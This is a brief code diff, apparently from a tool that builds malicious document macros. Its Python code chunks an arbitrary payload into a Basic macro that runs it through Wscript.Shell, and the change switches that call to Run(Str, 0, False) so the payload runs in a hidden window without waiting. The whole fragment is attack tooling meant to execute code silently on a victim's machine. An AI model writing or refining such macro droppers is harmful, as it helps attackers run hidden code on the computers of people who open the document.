@@ -22,7 +22,7 @@ Sub Main
         macro_payload = macro_payload + "        Str = Str + " + '"' + payload[i:i + 50] + '"\n'
 
     macro_payload = macro_payload + """
-	CreateObject("Wscript.Shell").Run Str
+	CreateObject("Wscript.Shell").Run(Str, 0, False)
 End Sub
 </script:module>"""
 
